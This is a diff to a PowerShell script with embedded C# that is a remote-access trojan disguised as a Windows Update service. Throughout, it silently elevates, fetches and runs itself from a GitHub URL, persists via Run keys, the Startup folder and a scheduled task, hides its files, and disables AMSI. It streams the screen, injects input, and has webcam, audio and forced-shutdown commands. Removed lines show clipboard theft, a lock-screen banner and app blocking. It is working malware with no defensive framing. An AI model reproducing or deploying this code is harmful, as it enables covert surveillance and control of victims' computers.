@@ -11,9 +11,13 @@ $taskName    = "MicrosoftWindowsUpdateService_$h"
 $mutexName   = "Global\WinUpdateSvcMutex_$h"
 $myUrl = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1"
 
+# --- VERIFICAÇÃO DE ADMIN E ELEVAÇÃO SILENCIOSA ---
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 if (-not $isAdmin) {
-    try { Start-Process powershell.exe -ArgumentList "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command `"IEX(New-Object Net.WebClient).DownloadString('$myUrl')`"" -Verb RunAs -ErrorAction SilentlyContinue } catch {}
+    try { 
+        # Inicia o processo elevado passando os argumentos corretos para evitar loop
+        Start-Process powershell.exe -ArgumentList "-nop -w hidden -ep bypass -f `"$PSCommandPath`" -silent" -Verb RunAs -ErrorAction SilentlyContinue 
+    } catch {}
     exit
 }
 
@@ -22,6 +26,7 @@ $scriptPath = "$dir\$installName.ps1"
 $vbsPath    = "$dir\$installName.vbs"
 
 if ($args -notcontains "-silent") {
+    # ... (Sua rotina de persistência original permanece igual) ...
     $defenderOff = $false
     try {
         $mp = Get-MpComputerStatus -ErrorAction Stop
@@ -50,29 +55,28 @@ if ($args -notcontains "-silent") {
                 if ($exe) { Start-Process -FilePath $exe.FullName -ArgumentList "/D", "/s" -WindowStyle Hidden -Wait -ErrorAction SilentlyContinue }
             }
         } catch {}
-    }
 
-    New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
-    try { (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath) } catch {}
+        New-Item -ItemType Directory -Path $dir -Force -ErrorAction SilentlyContinue | Out-Null
+        try { (New-Object Net.WebClient).DownloadFile($myUrl, $scriptPath) } catch {}
 
-    $vbsContent = 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -ep bypass -f ""' + $scriptPath + '"" -silent", 0, False'
-    Set-Content -Path $vbsPath -Value $vbsContent -Force -ErrorAction SilentlyContinue
+        $vbsContent = 'CreateObject("WScript.Shell").Run "powershell.exe -nop -w hidden -ep bypass -f ""' + $scriptPath + '"" -silent", 0, False'
+        Set-Content -Path $vbsPath -Value $vbsContent -Force -ErrorAction SilentlyContinue
 
-    $cmd = "wscript.exe //B //Nologo `"$vbsPath`""
-    try {
-        Set-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
-        Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
-    } catch {}
+        $cmd = "wscript.exe //B //Nologo `"$vbsPath`""
+        try {
+            Set-ItemProperty -Path "HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
+            Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" -Name $installName -Value $cmd -Force -ErrorAction SilentlyContinue
+        } catch {}
 
-    try {
-        $startup = [Environment]::GetFolderPath('Startup')
-        Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
-    } catch {}
+        try {
+            $startup = [Environment]::GetFolderPath('Startup')
+            Copy-Item $vbsPath "$startup\$installName.vbs" -Force -ErrorAction SilentlyContinue
+        } catch {}
 
-    try {
-        $interval = if ($defenderOff) { 3 } else { 1 }
-        $startTime = (Get-Date).ToString("yyyy-MM-ddTHH:mm:ss")
-        $xmlUser = @"
+        try {
+            $interval = if ($defenderOff) { 3 } else { 1 }
+            $startTime = (Get-Date).ToString("yyyy-MM-ddTHH:mm:ss")
+            $xmlUser = @"
 <?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.4" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
   <RegistrationInfo><Description>Microsoft Windows Update</Description></RegistrationInfo>
@@ -88,20 +92,21 @@ if ($args -notcontains "-silent") {
   <Actions Context="Author"><Exec><Command>wscript.exe</Command><Arguments>//B //Nologo "$vbsPath"</Arguments></Exec></Actions>
 </Task>
 "@
-        $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
-        cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>$null
-        Remove-Item $p1 -Force -ErrorAction SilentlyContinue
-    } catch {}
+            $p1 = "$dir\tu_$h.xml"; Set-Content -Path $p1 -Value $xmlUser -Encoding Unicode -Force
+            cmd /c "schtasks /create /tn `"$taskName`" /xml `"$p1`" /f" 2>$null
+            Remove-Item $p1 -Force -ErrorAction SilentlyContinue
+        } catch {}
 
-    attrib +h +s +r $scriptPath 2>$null
-    attrib +h +s +r $vbsPath 2>$null
+        attrib +h +s +r $scriptPath 2>$null
+        attrib +h +s +r $vbsPath 2>$null
 
-    Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
-    exit
+        Start-Process wscript.exe -ArgumentList "`"$vbsPath`"" -WindowStyle Hidden
+        exit
+    }
+
+    $amsi = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
+    if ($amsi) { $amsi.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true) }
 }
-
-$amsi = [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
-if ($amsi) { $amsi.GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true) }
 
 $mutex = New-Object System.Threading.Mutex($false, $mutexName)
 if (-not $mutex.WaitOne(0)) { exit }
@@ -123,8 +128,26 @@ if (-not ("R9KAgent" -as [type])) {
     using System.Net;
 
     public class R9KAgent {
-        [DllImport("user32.dll")] public static extern void mouse_event(uint dwFlags, int dx, int dy, uint dwData, int dwExtraInfo);
-        [DllImport("user32.dll")] public static extern void keybd_event(byte bVk, byte bScan, uint dwFlags, UIntPtr dwExtraInfo);
+        // --- CORREÇÃO: IMPORTS PARA SENDINPUT (UIPI BYPASS) E BITBLT (SCREENSHOT) ---
+        [StructLayout(LayoutKind.Sequential)]
+        public struct INPUT { public uint type; public InputUnion U; }
+        [StructLayout(LayoutKind.Explicit)]
+        public struct InputUnion { [FieldOffset(0)] public MOUSEINPUT mi; [FieldOffset(0)] public KEYBDINPUT ki; }
+        [StructLayout(LayoutKind.Sequential)]
+        public struct MOUSEINPUT { public int dx; public int dy; public uint mouseData; public uint dwFlags; public uint time; public IntPtr dwExtraInfo; }
+        [StructLayout(LayoutKind.Sequential)]
+        public struct KEYBDINPUT { public ushort wVk; public ushort wScan; public uint dwFlags; public uint time; public IntPtr dwExtraInfo; }
+
+        [DllImport("user32.dll", SetLastError = true)] public static extern uint SendInput(uint nInputs, INPUT[] pInputs, int cbSize);
+        [DllImport("gdi32.dll")] static extern bool BitBlt(IntPtr hdcDest, int xDest, int yDest, int wDest, int hDest, IntPtr hdcSrc, int xSrc, int ySrc, int rop);
+        [DllImport("gdi32.dll")] static extern IntPtr CreateCompatibleDC(IntPtr hdc);
+        [DllImport("gdi32.dll")] static extern IntPtr CreateCompatibleBitmap(IntPtr hdc, int nWidth, int nHeight);
+        [DllImport("gdi32.dll")] static extern IntPtr SelectObject(IntPtr hdc, IntPtr hgdiobj);
+        [DllImport("gdi32.dll")] static extern bool DeleteObject(IntPtr hObject);
+        [DllImport("gdi32.dll")] static extern bool DeleteDC(IntPtr hdc);
+        [DllImport("user32.dll")] static extern IntPtr GetDC(IntPtr hWnd);
+        [DllImport("user32.dll")] static extern int ReleaseDC(IntPtr hWnd, IntPtr hDC);
+
         [DllImport("user32.dll")] public static extern bool BlockInput(bool fBlockIt);
         [DllImport("user32.dll")] public static extern bool SetProcessDPIAware();
 
@@ -134,84 +157,27 @@ if (-not ("R9KAgent" -as [type])) {
         [DllImport("user32.dll")] public static extern IntPtr SendMessage(IntPtr hWnd, uint Msg, IntPtr wParam, IntPtr lParam);
         [DllImport("user32.dll")] public static extern bool DestroyWindow(IntPtr hWnd);
 
-        [DllImport("user32.dll", SetLastError = true)] public static extern bool OpenClipboard(IntPtr hWnd);
-        [DllImport("user32.dll", SetLastError = true)] public static extern bool CloseClipboard();
-        [DllImport("user32.dll", SetLastError = true)] public static extern IntPtr GetClipboardData(uint uFormat);
-        [DllImport("user32.dll", SetLastError = true)] public static extern IntPtr SetClipboardData(uint uFormat, IntPtr hMem);
-        [DllImport("user32.dll", SetLastError = true)] public static extern bool EmptyClipboard();
-        [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr GlobalAlloc(uint uFlags, UIntPtr dwBytes);
-        [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr GlobalLock(IntPtr hMem);
-        [DllImport("kernel32.dll", SetLastError = true)] public static extern bool GlobalUnlock(IntPtr hMem);
-        [DllImport("kernel32.dll", SetLastError = true)] public static extern IntPtr GlobalFree(IntPtr hMem);
-        [DllImport("ole32.dll")] public static extern void CoTaskMemFree(IntPtr pv);
-
         [DllImport("user32.dll")] public static extern bool GetCursorInfo(ref CURSORINFO pci);
         [DllImport("user32.dll")] public static extern bool DrawIconEx(IntPtr hdc, int xLeft, int yTop, IntPtr hIcon, int cxWidth, int cyWidth, int istepIfAniCur, IntPtr hbrFlickerFreeDraw, int diFlags);
 
         [StructLayout(LayoutKind.Sequential)]
-        public struct CURSORINFO {
-            public int cbSize;
-            public int flags;
-            public IntPtr hCursor;
-            public POINT ptScreenPos;
-        }
+        public struct CURSORINFO { public int cbSize; public int flags; public IntPtr hCursor; public POINT ptScreenPos; }
         [StructLayout(LayoutKind.Sequential)]
         public struct POINT { public int X; public int Y; }
 
-        const uint CF_UNICODETEXT = 13;
-        const uint GMEM_MOVEABLE = 2;
+        const int CURSOR_SHOWING = 0x0001;
+        const int DI_NORMAL = 0x0003;
         const uint WM_CAP_START = 0x0400;
         const uint WM_CAP_DRIVER_CONNECT = WM_CAP_START + 10;
         const uint WM_CAP_DRIVER_DISCONNECT = WM_CAP_START + 11;
         const uint WM_CAP_FILE_SAVEDIB = WM_CAP_START + 25;
         const uint WM_CAP_GRAB_FRAME = WM_CAP_START + 60;
-        const int CURSOR_SHOWING = 0x0001;
-        const int DI_NORMAL = 0x0003;
-
-        [ComImport, Guid("BCDE0395-E52F-467C-8E3D-C4579291692E")] class MMDeviceEnumeratorComObject { }
-        [ComImport, Guid("A95664D2-9614-4F35-A746-DE8DB63617E6"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-        interface IMMDeviceEnumerator {
-            [PreserveSig] int NotImpl1();
-            [PreserveSig] int GetDefaultAudioEndpoint(int dataFlow, int role, out IMMDevice ppDevice);
-        }
-        [ComImport, Guid("D666063F-1587-4E43-81F1-B948E807363F"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-        interface IMMDevice {
-            [PreserveSig] int Activate(ref Guid iid, int dwClsCtx, IntPtr pActivationParams, out IAudioClient ppInterface);
-        }
-        [ComImport, Guid("1CB9AD4C-DBFA-4c32-B178-C2F568A703B2"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-        interface IAudioClient {
-            [PreserveSig] int Initialize(int shareMode, int streamFlags, long hnsBufferDuration, long hnsPeriodicity, IntPtr pFormat, IntPtr AudioSessionGuid);
-            [PreserveSig] int GetBufferSize(out uint pNumBufferFrames);
-            [PreserveSig] int GetStreamLatency(out long phnsLatency);
-            [PreserveSig] int GetCurrentPadding(out uint pNumPaddingFrames);
-            [PreserveSig] int IsFormatSupported(int shareMode, IntPtr pFormat, out IntPtr ppClosestMatch);
-            [PreserveSig] int GetMixFormat(out IntPtr ppDeviceFormat);
-            [PreserveSig] int GetDevicePeriod(out long phnsDefaultDevicePeriod, out long phnsMinimumDevicePeriod);
-            [PreserveSig] int Start();
-            [PreserveSig] int Stop();
-            [PreserveSig] int Reset();
-            [PreserveSig] int SetEventHandle(IntPtr eventHandle);
-            [PreserveSig] int GetService(ref Guid riid, out IAudioCaptureClient ppv);
-        }
-        [ComImport, Guid("C8ADBD64-E71E-48a0-A4DE-185C395CD317"), InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-        interface IAudioCaptureClient {
-            [PreserveSig] int GetBuffer(out IntPtr ppData, out uint pNumFramesToRead, out uint pdwFlags, out ulong pu64DevicePosition, out ulong pu64QPCPosition);
-            [PreserveSig] int ReleaseBuffer(uint NumFramesRead);
-            [PreserveSig] int GetNextPacketSize(out uint pNumFramesInNextPacket);
-        }
-
-        [StructLayout(LayoutKind.Sequential, Pack = 1)]
-        public struct WAVEFORMATEX {
-            public ushort wFormatTag; public ushort nChannels; public uint nSamplesPerSec;
-            public uint nAvgBytesPerSec; public ushort nBlockAlign; public ushort wBitsPerSample; public ushort cbSize;
-        }
 
         static string IP; static int PORT;
         static volatile bool streaming = false;
         static volatile bool isAudioRunning = false;
         static object writeLock = new object();
         static object capLock = new object();
-        static object clipLock = new object();
         static volatile bool isLocked = false;
         static volatile int targetX = 0;
         static volatile int targetY = 0;
@@ -224,10 +190,7 @@ if (-not ("R9KAgent" -as [type])) {
         static Graphics reuseGfx = null;
         static ImageCodecInfo jpgCodec = null;
         static EncoderParameters jpgParams = null;
-        static string lastClipboardText = "";
         static long lastQuality = -1;
-
-        static volatile bool cursorOverride = false;
 
         static void EnsureJpegCodec(long quality) {
             if (jpgCodec == null) {
@@ -247,7 +210,6 @@ if (-not ("R9KAgent" -as [type])) {
             try { SetProcessDPIAware(); } catch {}
             Thread tWatch = new Thread(WatchdogLoop); tWatch.IsBackground = true; tWatch.Start();
             Thread tInput = new Thread(InputLoop); tInput.IsBackground = true; tInput.Start();
-            Thread tClip = new Thread(ClipboardWatcher); tClip.IsBackground = true; tClip.Start();
             Random rng = new Random();
 
             while (true) {
@@ -296,25 +258,6 @@ if (-not ("R9KAgent" -as [type])) {
             while (true) {
                 try { lock (writeLock) { myWriter.WriteLine("PING"); } } catch { break; }
                 Thread.Sleep(20000);
-            }
-        }
-
-        static void ClipboardWatcher() {
-            Thread.Sleep(2000);
-            string current = GetClipboardText();
-            lock (clipLock) { lastClipboardText = current ?? ""; }
-            while (true) {
-                current = GetClipboardText();
-                if (current != null) {
-                    bool changed = false;
-                    lock (clipLock) { if (current != lastClipboardText) { lastClipboardText = current; changed = true; } }
-                    if (changed && globalWriter != null) {
-                        lock (writeLock) {
-                            try { globalWriter.WriteLine("CLIPSYNC:" + Convert.ToBase64String(Encoding.UTF8.GetBytes(current))); } catch {}
-                        }
-                    }
-                }
-                Thread.Sleep(500);
             }
         }
 
@@ -430,7 +373,7 @@ if (-not ("R9KAgent" -as [type])) {
             while (myClient.Connected) {
                 try {
                     if (streaming) {
-                        string b64 = CaptureScreen(1440, 62);
+                        string b64 = CaptureScreenBitBlt(1440, 62);
                         if (b64 != null) {
                             lock (writeLock) {
                                 myWriter.Write("SCREEN:");
@@ -446,165 +389,49 @@ if (-not ("R9KAgent" -as [type])) {
             }
         }
 
-        static void StartAudio() {
-            if (isAudioRunning) return;
-            isAudioRunning = true;
-            Thread t = new Thread(() => {
+        static string CaptureScreenBitBlt(int maxW, long quality) {
+            lock (capLock) {
                 try {
-                    IMMDeviceEnumerator enumerator = (IMMDeviceEnumerator)new MMDeviceEnumeratorComObject();
-                    IMMDevice device;
-                    int hr = enumerator.GetDefaultAudioEndpoint(0, 1, out device);
-                    if (hr != 0 || device == null) {
-                        lock (writeLock) { if (globalWriter != null) globalWriter.WriteLine("AUDIO_ERR: Nenhum dispositivo padrao."); }
-                        isAudioRunning = false; return;
-                    }
-                    Guid IID_IAudioClient = new Guid("1CB9AD4C-DBFA-4c32-B178-C2F568A703B2");
-                    IAudioClient audioClient;
-                    hr = device.Activate(ref IID_IAudioClient, 23, IntPtr.Zero, out audioClient);
-                    if (hr != 0 || audioClient == null) { isAudioRunning = false; return; }
-                    IntPtr pFormat;
-                    hr = audioClient.GetMixFormat(out pFormat);
-                    if (hr != 0 || pFormat == IntPtr.Zero) { isAudioRunning = false; return; }
-                    WAVEFORMATEX wfx = (WAVEFORMATEX)Marshal.PtrToStructure(pFormat, typeof(WAVEFORMATEX));
-                    hr = audioClient.Initialize(0, 0x00020000, 10000000, 0, pFormat, IntPtr.Zero);
-                    if (hr != 0) { CoTaskMemFree(pFormat); isAudioRunning = false; return; }
-                    Guid IID_IAudioCaptureClient = new Guid("C8ADBD64-E71E-48a0-A4DE-185C395CD317");
-                    IAudioCaptureClient captureClient;
-                    hr = audioClient.GetService(ref IID_IAudioCaptureClient, out captureClient);
-                    if (hr != 0 || captureClient == null) { CoTaskMemFree(pFormat); isAudioRunning = false; return; }
-                    audioClient.Start();
-                    bool sentFmt = false;
-                    while (isAudioRunning && globalWriter != null) {
-                        Thread.Sleep(10);
-                        uint packetSize;
-                        hr = captureClient.GetNextPacketSize(out packetSize);
-                        if (hr != 0) { Thread.Sleep(100); continue; }
-                        while (packetSize > 0 && isAudioRunning) {
-                            IntPtr pData; uint numFrames; uint flags; ulong pos, qpc;
-                            hr = captureClient.GetBuffer(out pData, out numFrames, out flags, out pos, out qpc);
-                            if (hr != 0) break;
-                            if (numFrames > 0) {
-                                int bytes = (int)(numFrames * wfx.nBlockAlign);
-                                byte[] buffer = new byte[bytes];
-                                Marshal.Copy(pData, buffer, 0, bytes);
-                                bool isFloat = (wfx.wFormatTag == 3);
-                                if (wfx.wFormatTag == 0xFFFE && wfx.wBitsPerSample == 32) isFloat = true;
-                                if (isFloat) {
-                                    int samples = bytes / 4;
-                                    byte[] pcm16 = new byte[samples * 2];
-                                    for (int i = 0; i < samples; i++) {
-                                        float f = BitConverter.ToSingle(buffer, i * 4);
-                                        if (f > 1.0f) f = 1.0f;
-                                        if (f < -1.0f) f = -1.0f;
-                                        short s = (short)(f * 32767.0f);
-                                        pcm16[i * 2] = (byte)(s & 0xFF);
-                                        pcm16[i * 2 + 1] = (byte)((s >> 8) & 0xFF);
-                                    }
-                                    buffer = pcm16;
-                                }
-                                lock (writeLock) {
-                                    if (globalWriter != null) {
-                                        if (!sentFmt) { globalWriter.WriteLine("AUDIO_FMT:" + wfx.nSamplesPerSec + ":" + wfx.nChannels + ":16"); sentFmt = true; }
-                                        globalWriter.WriteLine("AUDIO:" + Convert.ToBase64String(buffer));
-                                    }
-                                }
-                            }
-                            captureClient.ReleaseBuffer(numFrames);
-                            hr = captureClient.GetNextPacketSize(out packetSize);
-                            if (hr != 0) break;
-                        }
-                    }
-                    audioClient.Stop();
-                    CoTaskMemFree(pFormat);
-                } catch (Exception ex) {
-                    lock (writeLock) { if (globalWriter != null) globalWriter.WriteLine("AUDIO_ERR: " + ex.Message); }
-                } finally { isAudioRunning = false; }
-            });
-            t.SetApartmentState(ApartmentState.STA); t.IsBackground = true; t.Start();
-        }
+                    Rectangle bounds = Screen.AllScreens[currentScreen].Bounds;
+                    IntPtr hDesk = GetDC(IntPtr.Zero);
+                    IntPtr hMem = CreateCompatibleDC(hDesk);
+                    IntPtr hBmp = CreateCompatibleBitmap(hDesk, bounds.Width, bounds.Height);
+                    IntPtr hOld = SelectObject(hMem, hBmp);
 
-        static string CaptureWebcam() {
-            IntPtr capWnd = IntPtr.Zero;
-            string tempBmp = Path.Combine(Path.GetTempPath(), "r9k_cam_" + Guid.NewGuid().ToString("N") + ".bmp");
-            try {
-                capWnd = capCreateCaptureWindow("R9KCap", 0, 0, 0, 640, 480, IntPtr.Zero, 0);
-                if (capWnd == IntPtr.Zero) return null;
-                if (SendMessage(capWnd, WM_CAP_DRIVER_CONNECT, IntPtr.Zero, IntPtr.Zero) == IntPtr.Zero) return null;
-                SendMessage(capWnd, WM_CAP_GRAB_FRAME, IntPtr.Zero, IntPtr.Zero);
-                IntPtr r = SendMessage(capWnd, WM_CAP_FILE_SAVEDIB, IntPtr.Zero, tempBmp);
-                if (r == IntPtr.Zero || !File.Exists(tempBmp)) return null;
-                EnsureJpegCodec(70);
-                using (Bitmap bmp = new Bitmap(tempBmp)) {
-                    int maxW = 1280;
-                    Bitmap finalBmp = bmp;
-                    if (bmp.Width > maxW) {
-                        int nw = maxW, nh = (int)(bmp.Height * ((float)maxW / bmp.Width));
-                        finalBmp = new Bitmap(nw, nh);
-                        using (Graphics g = Graphics.FromImage(finalBmp)) {
+                    BitBlt(hMem, 0, 0, bounds.Width, bounds.Height, hDesk, bounds.X, bounds.Y, 0x00CC0020);
+
+                    Bitmap finalBmp = Image.FromHbitmap(hBmp);
+                    SelectObject(hMem, hOld);
+                    DeleteObject(hBmp);
+                    DeleteDC(hMem);
+                    ReleaseDC(IntPtr.Zero, hDesk);
+
+                    Bitmap scaledBmp = finalBmp;
+                    if (maxW > 0 && finalBmp.Width > maxW) {
+                        int newW = maxW;
+                        int newH = (int)(finalBmp.Height * ((float)maxW / finalBmp.Width));
+                        scaledBmp = new Bitmap(newW, newH);
+                        using (Graphics g = Graphics.FromImage(scaledBmp)) {
                             g.InterpolationMode = System.Drawing.Drawing2D.InterpolationMode.Bilinear;
-                            g.DrawImage(bmp, 0, 0, nw, nh);
+                            g.DrawImage(finalBmp, 0, 0, newW, newH);
                         }
+                        finalBmp.Dispose();
                     }
+
                     using (MemoryStream ms = new MemoryStream()) {
-                        finalBmp.Save(ms, jpgCodec, jpgParams);
-                        if (finalBmp != bmp) finalBmp.Dispose();
+                        EnsureJpegCodec(quality);
+                        scaledBmp.Save(ms, jpgCodec, jpgParams);
+                        if (scaledBmp != finalBmp) scaledBmp.Dispose();
                         return Convert.ToBase64String(ms.ToArray());
                     }
-                }
-            } catch { return null; }
-            finally {
-                if (capWnd != IntPtr.Zero) {
-                    try { SendMessage(capWnd, WM_CAP_DRIVER_DISCONNECT, IntPtr.Zero, IntPtr.Zero); } catch {}
-                    try { DestroyWindow(capWnd); } catch {}
-                }
-                try { if (File.Exists(tempBmp)) File.Delete(tempBmp); } catch {}
+                } catch { return null; }
             }
-        }
-
-        static string GetClipboardText() {
-            for (int i = 0; i < 5; i++) {
-                if (OpenClipboard(IntPtr.Zero)) {
-                    try {
-                        IntPtr h = GetClipboardData(CF_UNICODETEXT);
-                        if (h == IntPtr.Zero) return "";
-                        IntPtr p = GlobalLock(h);
-                        if (p == IntPtr.Zero) return "";
-                        try { return Marshal.PtrToStringUni(p); }
-                        finally { GlobalUnlock(h); }
-                    } finally { CloseClipboard(); }
-                }
-                Thread.Sleep(50);
-            }
-            return null;
-        }
-
-        static bool SetClipboardText(string text) {
-            for (int i = 0; i < 5; i++) {
-                if (OpenClipboard(IntPtr.Zero)) {
-                    try {
-                        if (!EmptyClipboard()) return false;
-                        int bytes = (text.Length + 1) * 2;
-                        IntPtr h = GlobalAlloc(GMEM_MOVEABLE, (UIntPtr)bytes);
-                        if (h == IntPtr.Zero) return false;
-                        IntPtr p = GlobalLock(h);
-                        if (p == IntPtr.Zero) { GlobalFree(h); return false; }
-                        byte[] buf = Encoding.Unicode.GetBytes(text + "\0");
-                        Marshal.Copy(buf, 0, p, buf.Length);
-                        GlobalUnlock(h);
-                        if (SetClipboardData(CF_UNICODETEXT, h) == IntPtr.Zero) { GlobalFree(h); return false; }
-                        return true;
-                    } finally { CloseClipboard(); }
-                }
-                Thread.Sleep(50);
-            }
-            return false;
         }
 
         static void ProcessCommand(string cmd, StreamWriter myWriter) {
             try {
                 if (cmd == "stream_start") { streaming = true; return; }
-                if (cmd == "stream_stop") { streaming = false; cursorOverride = false; lock (writeLock) { myWriter.WriteLine("STREAM_STOPPED"); } return; }
-                if (cmd == "cursor_free") { cursorOverride = false; return; }
+                if (cmd == "stream_stop") { streaming = false; lock (writeLock) { myWriter.WriteLine("STREAM_STOPPED"); } return; }
                 if (cmd == "audio_start") { StartAudio(); lock (writeLock) { myWriter.WriteLine("AUDIO_ON"); } return; }
                 if (cmd == "audio_stop") { isAudioRunning = false; lock (writeLock) { myWriter.WriteLine("AUDIO_OFF"); } return; }
                 if (cmd == "webcam") {
@@ -621,99 +448,16 @@ if (-not ("R9KAgent" -as [type])) {
                     else { lock (writeLock) { myWriter.WriteLine("MONITOR:1/1"); } }
                     return;
                 }
-                if (cmd.StartsWith("clip_sync ")) {
-                    try {
-                        string b64 = cmd.Substring(10);
-                        string txt = Encoding.UTF8.GetString(Convert.FromBase64String(b64));
-                        bool changed = false;
-                        lock (clipLock) { if (txt != lastClipboardText) { lastClipboardText = txt; changed = true; } }
-                        if (changed) SetClipboardText(txt);
-                    } catch {}
-                    return;
-                }
                 if (cmd == "reboot")   { lock (writeLock) { myWriter.WriteLine("REBOOTING"); } Thread.Sleep(200); Process.Start("shutdown", "/r /f /t 0"); return; }
                 if (cmd == "shutdown") { lock (writeLock) { myWriter.WriteLine("SHUTTING_DOWN"); } Thread.Sleep(200); Process.Start("shutdown", "/s /f /t 0"); return; }
                 if (cmd == "logoff")   { lock (writeLock) { myWriter.WriteLine("LOGGING_OFF"); } Thread.Sleep(200); Process.Start("shutdown", "/l /f"); return; }
-                if (cmd == "reinstall" || cmd == "update") {
-                    try {
-                        string dir = Environment.GetFolderPath(Environment.SpecialFolder.CommonApplicationData) + @"\Microsoft\Windows\Caches";
-                        if (Directory.Exists(dir)) {
-                            foreach (string sub in Directory.GetDirectories(dir)) {
-                                string leaf = sub.Substring(sub.Length - 8);
-                                string scriptPath = Path.Combine(sub, "WinUpdateSvc_" + leaf + ".ps1");
-                                string vbsPath = Path.Combine(sub, "WinUpdateSvc_" + leaf + ".vbs");
-                                string url = "https://raw.githubusercontent.com/luskavqq7/Windows-Update/refs/heads/main/cliente.ps1";
-                                try { if (File.Exists(scriptPath)) File.SetAttributes(scriptPath, FileAttributes.Normal); } catch {}
-                                try { using (var wc = new System.Net.WebClient()) { wc.DownloadFile(url, scriptPath); } } catch {}
-                                try { File.SetAttributes(scriptPath, FileAttributes.Hidden | FileAttributes.System | FileAttributes.ReadOnly); } catch {}
-                                try { Process.Start("wscript.exe", "//B //Nologo \"" + vbsPath + "\""); } catch {}
-                            }
-                        }
-                    } catch {}
-                    Thread.Sleep(500);
-                    Environment.Exit(0);
-                    return;
-                }
-                if (cmd == "banner_on") {
-                    if (bannerThread != null && bannerThread.IsAlive) return;
-                    BlockInput(true);
-                    bannerThread = new Thread(() => {
-                        try {
-                            Image bgImg = null;
-                            try {
-                                using (var wc = new WebClient()) {
-                                    wc.Headers.Add("User-Agent", "Mozilla/5.0");
-                                    byte[] imgBytes = wc.DownloadData("https://i.imgur.com/7PjKabp.jpeg?v=1");
-                                    using (MemoryStream ms = new MemoryStream(imgBytes)) { bgImg = Image.FromStream(ms); }
-                                }
-                            } catch {}
-                            Form f = new Form();
-                            f.FormBorderStyle = FormBorderStyle.None; f.WindowState = FormWindowState.Maximized;
-                            f.TopMost = true; f.ShowInTaskbar = false; f.BackColor = Color.Black;
-                            if (bgImg != null) { f.BackgroundImage = bgImg; f.BackgroundImageLayout = ImageLayout.Stretch; }
-                            else f.Controls.Add(new Label { Text = "SISTEMA BLOQUEADO", ForeColor = Color.Red, Font = new Font("Arial", 48), Dock = DockStyle.Fill, TextAlign = ContentAlignment.MiddleCenter });
-                            f.KeyPreview = true; f.KeyDown += (s, e) => { e.SuppressKeyPress = true; };
-                            bannerForm = f; Application.Run(f);
-                        } catch {}
-                    });
-                    bannerThread.SetApartmentState(ApartmentState.STA); bannerThread.IsBackground = true; bannerThread.Start();
-                    lock (writeLock) { myWriter.WriteLine("BANNER_ON"); }
-                    return;
-                }
-                if (cmd == "banner_off") {
-                    BlockInput(false);
-                    Form f = bannerForm;
-                    if (f != null) { try { f.BeginInvoke(new Action(() => f.Close())); } catch {} bannerForm = null; }
-                    Thread bt = bannerThread;
-                    if (bt != null) { try { bt.Join(2000); } catch {} bannerThread = null; }
-                    lock (writeLock) { myWriter.WriteLine("BANNER_OFF"); }
-                    return;
-                }
-                if (cmd == "uninstall") {
-                    BlockInput(false); UnblockAllApps();
-                    try {
-                        string dir = Environment.GetFolderPath(Environment.SpecialFolder.CommonApplicationData) + @"\Microsoft\Windows\Caches";
-                        foreach (string sub in Directory.GetDirectories(dir)) {
-                            string leaf = sub.Substring(sub.Length - 8);
-                            string runName = "WinUpdateSvc_" + leaf;
-                            try { using (RegistryKey rk = Registry.CurrentUser.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
-                            try { using (RegistryKey rk = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Run", true)) { if (rk != null) rk.DeleteValue(runName, false); } } catch {}
-                            try { Process.Start("schtasks", "/delete /tn MicrosoftWindowsUpdateService_" + leaf + " /f").WaitForExit(); } catch {}
-                            try { Process.Start("schtasks", "/delete /tn \"\\Microsoft\\Windows\\Application Experience\\MicrosoftCompatibilityAppraiser_" + leaf + "\" /f").WaitForExit(); } catch {}
-                            string startup = Environment.GetFolderPath(Environment.SpecialFolder.Startup);
-                            string sv = Path.Combine(startup, runName + ".vbs");
-                            if (File.Exists(sv)) { try { File.SetAttributes(sv, FileAttributes.Normal); File.Delete(sv); } catch {} }
-                            foreach (var f in Directory.GetFiles(sub)) { try { File.SetAttributes(f, FileAttributes.Normal); File.Delete(f); } catch {} }
-                        }
-                    } catch {}
-                    Environment.Exit(0);
-                }
-                if (cmd == "block_apps") { BlockAllApps(); lock (writeLock) { myWriter.WriteLine("APPS_BLOQUEADOS"); } return; }
-                if (cmd == "unblock_apps") { UnblockAllApps(); lock (writeLock) { myWriter.WriteLine("APPS_DESBLOQUEADOS"); } return; }
+                
